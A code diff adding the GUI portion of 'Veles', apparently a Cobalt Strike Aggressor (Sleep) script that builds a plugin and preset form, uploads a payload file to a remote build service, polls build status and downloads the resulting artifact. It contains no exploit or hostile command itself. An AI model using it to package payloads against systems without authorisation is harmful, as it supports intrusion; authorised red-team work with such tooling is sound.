+    [$page setBorder: [BorderFactory createEmptyBorder: 10, 12, 12, 12]];
+    $title = "" . [$category get: "title"];
+    $description = "" . [$category get: "description"];
+    [$page add: veles_heading($title)];
+    if ($description ne "" && $description ne "null") {
+        $d = [new JLabel: $description];
+        [$d setBorder: [BorderFactory createEmptyBorder: 0, 8, 10, 8]];
+        [$page add: $d];
+    }
+
+    @plugins = @();
+    for ($i = 0; $i < size(@veles_plugins); $i++) {
+        $plugin = @veles_plugins[$i];
+        $plugin_id = "" . [$plugin get: "id"];
+        if (substr($plugin_id, 0, strlen($id) + 1) eq ($id . ".")) { push(@plugins, $plugin); }
+    }
+    @defaults = @();
+    if ($config_path ne "" && $config_path ne "null") {
+        $initial = veles_get_path([$veles_schema get: "initialConfiguration"], $config_path);
+        if (-isarray $initial) { @defaults = veles_array($initial); }
+        else if ($initial !is $null) { @defaults = @("$initial"); }
+    }
+
+    if ($selection eq "single" && size(@plugins) > 0) {
+        $combo = [new JComboBox];
+        @values = @();
+        for ($i = 0; $i < size(@plugins); $i++) {
+            $plugin = @plugins[$i];
+            $short = veles_plugin_short_id([$plugin get: "id"]);
+            [$combo addItem: veles_plugin_name($plugin)];
+            push(@values, $short);
+            if (size(@defaults) > 0 && "$short" eq ("" . @defaults[0])) { [$combo setSelectedIndex: $i]; }
+        }
+        [$combo setMaximumSize: [new Dimension: [Integer MAX_VALUE], 30]];
+        %selector = %(type => "single", widget => $combo, values => @values, config_path => $config_path);
+        %veles_selectors[$id] = %selector;
+        [$combo addActionListener: lambda({ veles_update_category_groups($category_id); }, $category_id => $id)];
+        $selector_panel = [new JPanel: [new BorderLayout]];
+        [$selector_panel setAlignmentX: 0.0];
+        [$selector_panel setBorder: [BorderFactory createTitledBorder: "Select provider"]];
+        [$selector_panel setMaximumSize: [new Dimension: [Integer MAX_VALUE], 64]];
+        [$selector_panel add: [BorderLayout CENTER], $combo];
+        [$page add: $selector_panel];
+        [$page add: [Box createVerticalStrut: 8]];
+    }
+    else if (($selection eq "multiple" || $selection eq "ordered") && size(@plugins) > 0) {
+        $columns = 1;
+        if ($selection eq "multiple") { $columns = 2; }
+        $grid = [new JPanel: [new GridLayout: 0, $columns, 8, 2]];
+        [$grid setAlignmentX: 0.0];
+        [$grid setBorder: [BorderFactory createTitledBorder: "Enable plugins"]];
+        @checks = @();
+        @values = @();
+        for ($i = 0; $i < size(@plugins); $i++) {
+            $plugin = @plugins[$i];
+            $short = veles_plugin_short_id([$plugin get: "id"]);
+            $check = [new JCheckBox: veles_plugin_name($plugin)];
+            [$check setSelected: array_contains(@defaults, $short)];
+            [$check addActionListener: lambda({ veles_update_category_groups($category_id); }, $category_id => $id)];
+            [$grid add: $check];
+            push(@checks, $check);
+            push(@values, $short);
+        }
+        $rows = (size(@plugins) + $columns - 1) / $columns;
+        $selector_height = ($rows * 28) + 28;
+        [$grid setMaximumSize: [new Dimension: [Integer MAX_VALUE], $selector_height]];
+        %selector = %(type => $selection, checks => @checks, values => @values, config_path => $config_path);
+        %veles_selectors[$id] = %selector;
+        [$page add: $grid];
+        [$page add: [Box createVerticalStrut: 8]];
+    }
+
+    for ($i = 0; $i < size(@plugins); $i++) {
+        $plugin = @plugins[$i];
+        $plugin_id = "" . [$plugin get: "id"];
+        $short = veles_plugin_short_id($plugin_id);
+        @plugin_fields = veles_fields_for_owner($plugin_id);
+        if (size(@plugin_fields) == 0) { continue; }
+        $group = veles_add_field_rows(@plugin_fields);
+        [$group setBorder: [BorderFactory createTitledBorder: veles_plugin_name($plugin)]];
+        [$group setVisible: 0];
+        %veles_groups[$id . "." . $short] = $group;
+        [$page add: $group];
+        [$page add: [Box createVerticalStrut: 6]];
+    }
+
+    @core = @();
+    for ($i = 0; $i < size(@veles_fields); $i++) {
+        $field = @veles_fields[$i];
+        if (("" . [$field get: "owner"]) ne "core") { continue; }
+        $target = "" . [$field get: "section"];
+        if ($target eq "" || $target eq "null") { $target = "build"; }
+        if ($target eq $id) { push(@core, $field); }
+    }
+    if (size(@core) > 0) {
+        $group = veles_add_field_rows(@core);
+        [$page add: $group];
+    }
+    veles_update_category_groups($id);
+    veles_refresh_field_visibility();
+    [$page add: [Box createVerticalGlue]];
+    return veles_make_scroll($page);
+}
+
+sub veles_render_generate {
+    local('$root $top $refresh $build $split $categories $fields $plugins $i $category $id $label $page');
+    %veles_entries = %();
+    %veles_selectors = %();
+    %veles_groups = %();
+    @veles_categories = @();
+    @veles_fields = veles_array([$veles_schema get: "fields"]);
+    @veles_plugins = veles_array([$veles_schema get: "plugins"]);
+
+    $root = [new JPanel: [new BorderLayout: 8, 8]];
+    [$root setBorder: [BorderFactory createEmptyBorder: 8, 8, 8, 8]];
+    $top = [new JPanel: [new BorderLayout: 8, 0]];
+    $veles_preset_combo = [new JComboBox];
+    [$veles_preset_combo addItem: "No preset"];
+    foreach $name (keys(%veles_presets)) { [$veles_preset_combo addItem: $name]; }
+    [$veles_preset_combo addActionListener: &veles_apply_selected_preset];
+    $refresh = [new JButton: "Refresh"];
+    [$refresh addActionListener: &veles_refresh_generate];
+    [$top add: [BorderLayout WEST], [new JLabel: "Preset"]];
+    [$top add: [BorderLayout CENTER], $veles_preset_combo];
+    [$top add: [BorderLayout EAST], $refresh];
+    [$root add: [BorderLayout NORTH], $top];
+
+    $veles_generate_content = [new JTabbedPane: [JTabbedPane LEFT]];
+    $categories = [$veles_schema get: "categories"];
+    for ($i = 0; $i < size($categories); $i++) {
+        $category = $categories[$i];
+        $id = "" . [$category get: "id"];
+        push(@veles_categories, $category);
+        $label = "" . [$category get: "label"];
+        $page = veles_render_category($category);
+        [$veles_generate_content addTab: $label, $page];
+    }
+    [$root add: [BorderLayout CENTER], $veles_generate_content];
+
+    $actions = [new JPanel: [new FlowLayout: [FlowLayout RIGHT]]];
+    $build = [new JButton: "Build artifact"];
+    [$build addActionListener: &veles_submit_build];
+    [$actions add: $build];
+    [$root add: [BorderLayout SOUTH], $actions];
+
+    [$veles_generate_screen removeAll];
+    [$veles_generate_screen add: [BorderLayout CENTER], $root];
+    [$veles_generate_screen revalidate];
+    [$veles_generate_screen repaint];
+    [$veles_screens setSelectedIndex: 1];
+    veles_log("Schema and " . size(keys(%veles_presets)) . " preset(s) loaded.");
+}
+
+sub veles_entry_standard_file {
+    local('%entry $combo $index @values');
+    %entry = $1;
+    $combo = %entry["standard_combo"];
+    if ($combo is $null) { return $null; }
+    $index = [$combo getSelectedIndex];
+    @values = %entry["standard_values"];
+    if ($index > 0 && $index < size(@values)) { return @values[$index]; }
+    return $null;
+}
+
+sub veles_entry_value {
+    local('%entry $widget $index @values $text @items');
+    %entry = $1;
+    $widget = %entry["widget"];
+    if (%entry["kind"] eq "payload" || %entry["kind"] eq "file") { return [$widget getText]; }
+    $class = [[$widget getClass] getName];
+    if ($class eq "javax.swing.JComboBox") {
+        $index = [$widget getSelectedIndex];
+        @values = %entry["values"];
+        if ($index >= 0) { return @values[$index]; }
+        return $null;
+    }
+    if ($class eq "javax.swing.JCheckBox") { return [Boolean valueOf: [$widget isSelected]]; }
+    if ($class eq "javax.swing.JSpinner") { return [$widget getValue]; }
+    $text = veles_trim([$widget getText]);
+    if (%entry["field_type"] eq "array") {
+        @items = @();
+        foreach $item (split(",", $text)) { if (veles_trim($item) ne "") { push(@items, veles_trim($item)); } }
+        return @items;
+    }
+    if ($text eq "") { return $null; }
+    return $text;
+}
+
+sub veles_set_entry_value {
+    local('%entry $widget $value $class @values $i $selected');
+    %entry = $1;
+    $value = $2;
+    $widget = %entry["widget"];
+    if (%entry["kind"] eq "payload" || %entry["kind"] eq "file") {
+        %entry["path_value"] = $value;
+        if (%entry["standard_combo"] !is $null) { [%entry["standard_combo"] setSelectedIndex: 0]; }
+        if ($value is $null) { [$widget setText: ""]; }
+        return;
+    }
+    $class = [[$widget getClass] getName];
+    if ($class eq "javax.swing.JComboBox") {
+        @values = %entry["values"];
+        for ($i = 0; $i < size(@values); $i++) { if (("" . @values[$i]) eq "$value") { [$widget setSelectedIndex: $i]; return; } }
+    }
+    else if ($class eq "javax.swing.JCheckBox") {
+        $selected = 0;
+        if ("$value" eq "true" || "$value" eq "1") { $selected = 1; }
+        [$widget setSelected: $selected];
+    }
+    else if ($class eq "javax.swing.JSpinner") { if ($value !is $null) { [$widget setValue: $value]; } }
+    else if (-isarray $value) { [$widget setText: join(",", veles_array($value))]; }
+    else {
+        if ($value is $null) { [$widget setText: ""]; }
+        else { [$widget setText: "$value"]; }
+    }
+}
+
+sub veles_set_selector {
+    local('%selector $value $widget @values @checks $i $item @wanted');
+    %selector = %veles_selectors[$1];
+    if (%selector is $null) { return; }
+    if (%selector["type"] eq "single") {
+        $value = @_[1];
+        $widget = %selector["widget"];
+        @values = %selector["values"];
+        for ($i = 0; $i < size(@values); $i++) { if (("" . @values[$i]) eq "$value") { [$widget setSelectedIndex: $i]; return; } }
+    }
+    else {
+        @wanted = @();
+        for ($i = 1; $i < size(@_); $i++) {
+            $value = @_[$i];
+            if (-isarray $value) {
+                foreach $item (veles_array($value)) { push(@wanted, $item); }
+            }
+            else if ($value !is $null) { push(@wanted, $value); }
+        }
+        @values = %selector["values"];
+        @checks = %selector["checks"];
+        for ($i = 0; $i < size(@checks); $i++) { [@checks[$i] setSelected: array_contains(@wanted, "" . @values[$i])]; }
+    }
+}
+
+sub veles_apply_selected_preset {
+    local('$name $preset $config $category $id $path $value %entry');
+    $name = "" . [$veles_preset_combo getSelectedItem];
+    if ($name eq "No preset") { $config = [$veles_schema get: "initialConfiguration"]; }
+    else { $config = [%veles_presets[$name] get: "configuration"]; }
+    foreach $category (@veles_categories) {
+        $id = "" . [$category get: "id"];
+        $path = "" . [$category get: "configPath"];
+        if ($path ne "" && $path ne "null") { veles_set_selector($id, veles_get_path($config, $path)); }
+    }
+    foreach $path (keys(%veles_entries)) {
+        %entry = %veles_entries[$path];
+        $value = veles_get_path($config, $path);
+        if ($value is $null) { $value = [%entry["field"] get: "default"]; }
+        veles_set_entry_value(%entry, $value);
+    }
+    foreach $category (@veles_categories) { veles_update_category_groups("" . [$category get: "id"]); }
+}
+
+sub veles_visible_when {
+    local('$condition $path $operator $expected $current %entry');
+    $condition = [$1 get: "visibleWhen"];
+    if ($condition is $null) { return 1; }
+    $path = "" . [$condition get: "path"];
+    $operator = "" . [$condition get: "operator"];
+    $expected = [$condition get: "value"];
+    %entry = %veles_entries[$path];
+    if (%entry is $null) { $current = veles_get_path([$veles_schema get: "initialConfiguration"], $path); }
+    else { $current = veles_entry_value(%entry); }
+    if ($operator eq "not-equals") {
+        if ("$current" ne "$expected") { return 1; }
+        return 0;
+    }
+    if ("$current" eq "$expected") { return 1; }
+    return 0;
+}
+
+sub veles_refresh_field_visibility {
+    local('$path %entry $row $field');
+    foreach $path (keys(%veles_entries)) {
+        %entry = %veles_entries[$path];
+        $row = %entry["row"];
+        if ($row is $null) { continue; }
+        $field = %entry["field"];
+        [$row setVisible: veles_visible_when($field)];
+    }
+    if ($veles_generate_content !is $null) {
+        [$veles_generate_content revalidate];
+        [$veles_generate_content repaint];
+    }
+}
+
+sub veles_upload_name {
+    local('$field $accept $ext $key @parts');
+    $field = $1;
+    $accept = "" . [$field get: "accept"];
+    $ext = ".bin";
+    if ($accept ne "" && $accept ne "null") {
+        @parts = split(",", $accept);
+        $ext = veles_trim(@parts[0]);
+        if (substr($ext, 0, 1) ne ".") { $ext = "." . $ext; }
+    }
+    $key = replace("" . [$field get: "key"], "\\.", "_");
+    return $key . $ext;
+}
+
+sub veles_submit_build {
+    local('%result %selected_owners $category $id $path @names $name $selected_name %entry $field $owner $value $standard_file @missing $payload_path $payload_reference @attachments @attachment_paths $service_url $username $password $busy_holder $token_holder $screens $status_id $status_state $status_message $status_log $status_progress $root');
+    if ([$veles_busy get]) { return; }
+    %result = %();
+    %selected_owners = %();
+    foreach $category (@veles_categories) {
+        $id = "" . [$category get: "id"];
+        $path = "" . [$category get: "configPath"];
+        if ($path eq "" || $path eq "null") { continue; }
+        @names = veles_selected_names($id);
+        if (("" . [$category get: "selection"]) eq "single") {
+            $selected_name = $null;
+            if (size(@names) > 0) { $selected_name = @names[0]; }
+            %result = veles_set_path(%result, $path, $selected_name);
+        }
+        else { %result = veles_set_path(%result, $path, @names); }
+        foreach $name (@names) { %selected_owners[$id . "." . $name] = 1; }
+    }
+
+    @missing = @();
+    $payload_path = "";
+    $payload_reference = "";
+    @attachments = @();
+    @attachment_paths = @();
+    foreach $path (keys(%veles_entries)) {
+        %entry = %veles_entries[$path];
+        $field = %entry["field"]; 
+        $owner = "" . [$field get: "owner"];
+        if ($owner ne "core" && !%selected_owners[$owner]) { continue; }
+        if (!veles_visible_when($field)) { continue; }
+        $value = veles_entry_value(%entry);
+        $standard_file = veles_entry_standard_file(%entry);
+        if (("" . [$field get: "required"]) eq "true" && !veles_present($value) && !veles_present($standard_file)) {
+            if (%entry["kind"] eq "payload" || !veles_present(%entry["path_value"])) { push(@missing, "" . [$field get: "label"]); }
+        }
+        if (%entry["kind"] eq "payload") {
+            if (veles_present($standard_file)) { $payload_reference = "$standard_file"; }
+            else if (veles_present($value)) { $payload_path = "$value"; }
+            continue;
+        }
+        if (%entry["kind"] eq "file") {
+            if (veles_present($value)) {
+                push(@attachments, %(path => $path, file => "$value", name => veles_upload_name($field)));
+                push(@attachment_paths, $path);
+            }
+            else if (veles_present(%entry["path_value"])) { %result = veles_set_path(%result, $path, %entry["path_value"]); }
+            continue;
+        }
+        if ($value is $null) { $value = [$field get: "default"]; }
+        if ($value !is $null && (veles_present($value) || -isarray $value)) { %result = veles_set_path(%result, $path, $value); }
+    }
+    if (size(@missing) > 0) { show_message("Required fields are missing:\n\n- " . join("\n- ", @missing)); return; }
+
+    veles_set_busy(1);
+    veles_status_reset("Submitting build…");
+    [$veles_screens setSelectedIndex: 2];
+    $service_url = veles_normalize_url([$veles_url_field getText]);
+    $username = veles_trim([$veles_user_field getText]);
+    $password = [$veles_password get];
+    $busy_holder = $veles_busy;
+    $token_holder = $veles_token;
+    $screens = $veles_screens;
+    $status_id = $veles_status_id;
+    $status_state = $veles_status_state;
+    $status_message = $veles_status_message;
+    $status_log = $veles_status_log;
+    $status_progress = $veles_status_progress;
+    $root = $veles_root;
+    fork({
+        try {
+            $token = veles_login($service_url, $login_user, $login_password, $shared_token);
+            $artifact = veles_post_artifact($token, %configuration, $payload_file, $standard_payload, @files, @file_paths, $service_url);
+            veles_ui(lambda({
+                $id = "" . [$artifact_value get: "id"];
+                veles_status_update($id, "queued", "Build submitted.");
+            }, $artifact_value => $artifact));
+            veles_poll_build($token, "" . [$artifact get: "id"], $service_url);
+        }
+        catch $exception {
+            veles_ui(lambda({ veles_status_update("Unknown", "failed", $message); [$shared_busy set: 0]; show_message($message); },
+                $shared_busy => $busy_holder, $message => "$exception"));
+        }
+    }, %configuration => %result, $payload_file => $payload_path, $standard_payload => $payload_reference, @files => @attachments,
+       @file_paths => @attachment_paths, $service_url => $service_url, $login_user => $username,
+       $login_password => $password, $shared_token => $token_holder, $busy_holder => $busy_holder,
+       $veles_busy => $busy_holder, $veles_token => $token_holder, $veles_screens => $screens,
+       $veles_status_id => $status_id, $veles_status_state => $status_state,
+       $veles_status_message => $status_message, $veles_status_log => $status_log,
+       $veles_status_progress => $status_progress, $veles_root => $root);
+}
+
+sub veles_multipart_text {
+    local('$out $boundary $name $value');
+    $out = $1; $boundary = $2; $name = $3; $value = $4;
+    [$out writeBytes: "--" . $boundary . "\r\n"];
+    [$out writeBytes: "Content-Disposition: form-data; name=\"" . $name . "\"\r\n\r\n"];
+    [$out write: ["$value" getBytes: [StandardCharsets UTF_8]]];
+    [$out writeBytes: "\r\n"];
+}
+
+sub veles_multipart_file {
+    local('$out $boundary $name $filename $path $file $bytes');
+    $out = $1; $boundary = $2; $name = $3; $filename = $4; $path = $5;
+    [$out writeBytes: "--" . $boundary . "\r\n"];
+    [$out writeBytes: "Content-Disposition: form-data; name=\"" . $name . "\"; filename=\"" . replace($filename, "\"", "") . "\"\r\n"];
+    [$out writeBytes: "Content-Type: application/octet-stream\r\n\r\n"];
+    $file = [new File: $path];
+    $bytes = [Files readAllBytes: [$file toPath]];
+    [$out write: $bytes];
+    [$out writeBytes: "\r\n"];
+}
+
+sub veles_post_artifact {
+    local('$token %configuration $payload $payload_reference @files @paths $base_url $url $i %upload $encoded_name $encoded_path $attachment_spec $raw @args %response');
+    $token = $1; %configuration = $2; $payload = $3; $payload_reference = $4; @files = $5; @paths = $6; $base_url = $7;
+    if ($base_url is $null || "$base_url" eq "") { $base_url = [$veles_url_field getText]; }
+    $url = veles_normalize_url($base_url) . "/api/v1/artifacts";
+    $attachment_spec = "";
+    for ($i = 0; $i < size(@files); $i++) {
+        %upload = @files[$i];
+        $encoded_name = veles_helper_invoke("encode", @("" . %upload["name"]));
+        $encoded_path = veles_helper_invoke("encode", @("" . %upload["file"]));
+        if ($attachment_spec ne "") { $attachment_spec = $attachment_spec . "\n"; }
+        $attachment_spec = $attachment_spec . $encoded_name . ":" . $encoded_path;
+    }
+    @args = @($url, $token, veles_json_encode(%configuration), $payload, $payload_reference,
+              $attachment_spec, veles_json_encode(@paths), "20000", "20000");
+    $raw = veles_helper_invoke("postArtifact", @args);
+    %response = veles_helper_response($raw);
+    if (%response["code"] != 202) {
+        veles_raise("Build request failed (HTTP " . %response["code"] . "): " . veles_api_error(%response["body"]));
+    }
+    return veles_json_decode(%response["body"]);
+}
+
+### Build status + download ###################################################
+
+sub veles_build_status_screen {
+    local('$root $summary $labels $north');
+    $root = [new JPanel: [new BorderLayout: 8, 8]];
+    [$root setBorder: [BorderFactory createEmptyBorder: 8, 8, 8, 8]];
+    $summary = [new JPanel: [new GridLayout: 3, 2, 8, 6]];
+    $veles_status_id = [new JLabel: "No active build"];
+    $veles_status_state = [new JLabel: "Idle"];
+    $veles_status_message = [new JLabel: "Submit an artifact from Generate to begin."];
+    [$summary add: [new JLabel: "Build ID"]]; [$summary add: $veles_status_id];
+    [$summary add: [new JLabel: "Status"]]; [$summary add: $veles_status_state];
+    [$summary add: [new JLabel: "Message"]]; [$summary add: $veles_status_message];
+    $veles_status_progress = [new JProgressBar];
+    [$veles_status_progress setStringPainted: 1];
+    [$veles_status_progress setString: "Idle"];
+    $north = [new JPanel];
+    [$north setLayout: [new BoxLayout: $north, [BoxLayout Y_AXIS]]];
+    [$north add: veles_heading("Current build")];
+    [$north add: $summary];
+    [$north add: $veles_status_progress];
+    [$root add: [BorderLayout NORTH], $north];
+    $veles_status_log = [new JTextArea];
+    [$veles_status_log setEditable: 0];
+    [$veles_status_log setLineWrap: 1];
+    [$veles_status_log setWrapStyleWord: 1];
+    [$root add: [BorderLayout CENTER], veles_make_scroll($veles_status_log)];
+    return $root;
+}
+
+sub veles_status_reset {
+    [$veles_status_id setText: "Pending"];
+    [$veles_status_state setText: "Submitting"];
+    [$veles_status_message setText: $1];
+    [$veles_status_log setText: ""];
+    [$veles_status_progress setIndeterminate: 1];
+    [$veles_status_progress setString: "Submitting"]; 
+}
+
+sub veles_status_update {
+    local('$id $state $message');
+    $id = $1; $state = $2; $message = $3;
+    [$veles_status_id setText: $id];
+    [$veles_status_state setText: $state];
+    [$veles_status_message setText: $message];
+    [$veles_status_log append: "[" . formatDate("HH:mm:ss") . "] " . $state . " — " . $message . "\n"];
+    [$veles_status_log setCaretPosition: [[$veles_status_log getDocument] getLength]];
+    [$veles_status_progress setString: $state];
+}
+
+sub veles_poll_build {
+    local('$token $id $base_url $artifact $state $message $log %response');
+    $token = $1; $id = $2; $base_url = $3;
+    while (1) {
+        $artifact = veles_fetch_json("/api/v1/artifacts/" . [URLEncoder encode: $id, "UTF-8"] . "/status", $token, $base_url);
+        $state = "" . [$artifact get: "status"];
+        $message = "" . [$artifact get: "message"];
+        veles_ui(lambda({ veles_status_update($build_id, $build_state, $build_message); }, $build_id => $id, $build_state => $state, $build_message => $message));
+        if ($state eq "succeeded") {
+            veles_ui(lambda({ veles_choose_download($auth_token, $build_id, $service_url); }, $auth_token => $token, $build_id => $id, $service_url => $base_url));
+            return;
+        }
+        if ($state eq "failed" || $state eq "cancelled") {
+            try {
+                %response = veles_http("GET", "/api/v1/artifacts/" . [URLEncoder encode: $id, "UTF-8"] . "/log", $token, $null, "", 20000, $base_url);
+                $log = %response["body"];
+                veles_ui(lambda({ [$veles_status_log append: "\nBuild log:\n" . $log_value . "\n"]; veles_set_busy(0); }, $log_value => $log));
+            }
+            catch $ignored { veles_ui(lambda({ veles_set_busy(0); })); }
+            return;
+        }
+        sleep(2000);
+    }
+}
+
+sub veles_choose_download {
+    local('$token $id $base_url $chooser $suggested $path');
+    $token = $1; $id = $2; $base_url = $3;
+    $suggested = "veles-" . $id . ".bin";
+    $chooser = [new JFileChooser];
+    [$chooser setDialogTitle: "Save Veles artifact"];
+    [$chooser setSelectedFile: [new File: $suggested]];
+    if ([$chooser showSaveDialog: $veles_root] != [JFileChooser APPROVE_OPTION]) {
+        veles_status_update($id, "download ready", "Artifact download was cancelled before transfer.");
+        veles_set_busy(0);
+        return;
+    }
+    $path = [[$chooser getSelectedFile] getAbsolutePath];
+    veles_status_update($id, "downloading", "Downloading artifact to " . $path . ". Large outputs may take several minutes.");
+    [$veles_status_progress setIndeterminate: 1];
+    [$veles_status_progress setString: "Downloading"]; 
+    fork({
+        try { veles_download_artifact($auth_token, $build_id, $save_path, $service_url); }
+        catch $exception { veles_ui(lambda({ veles_status_update($build_id, "download failed", $message); [$veles_status_progress setIndeterminate: 0]; veles_set_busy(0); show_message($message); }, $build_id => $build_id, $message => "$exception")); }
+    }, $auth_token => $token, $build_id => $id, $save_path => $path, $service_url => $base_url,
+       $veles_status_id => $veles_status_id, $veles_status_state => $veles_status_state,
+       $veles_status_message => $veles_status_message, $veles_status_log => $veles_status_log,
+       $veles_status_progress => $veles_status_progress, $veles_busy => $veles_busy);
+}
+
+sub veles_download_artifact {
+    local('$token $id $path $base_url $url $raw @args %response $total');
+    $token = $1; $id = $2; $path = $3; $base_url = $4;
+    if ($base_url is $null || "$base_url" eq "") { $base_url = [$veles_url_field getText]; }
+    $url = veles_normalize_url($base_url) . "/api/v1/artifacts/" . [URLEncoder encode: $id, "UTF-8"] . "/download";
+    @args = @($url, $token, $path, "20000", "600000");
+    $raw = veles_helper_invoke("download", @args);
+    %response = veles_helper_response($raw);
+    if (%response["code"] != 200) {
+        veles_raise("Artifact download failed (HTTP " . %response["code"] . "): " . %response["body"]);
+    }
+    $total = %response["body"];
+    veles_ui(lambda({
+        veles_status_update($build_id, "saved", "Artifact saved to " . $save_path . " (" . veles_format_size($bytes) . ")");
+        [$veles_status_progress setIndeterminate: 0];
+        [$veles_status_progress setValue: 100];
+        [$veles_status_progress setString: "Saved"];
+        veles_set_busy(0);
+        show_message("Artifact saved to\n" . $save_path);
+    }, $build_id => $id, $save_path => $path, $bytes => $total));
+}
+
+### Menu + lifecycle ##########################################################
+
+menubar("Veles", "veles_menu");
+
+popup veles_menu {
+    item "Open workspace" {
+        veles_open_workspace();
+    }
+}
+
+on ready {
+    veles_build_workspace();
+}
+
+on unload {
+    if ($veles_root !is $null) { removeTab($veles_root); }
+}
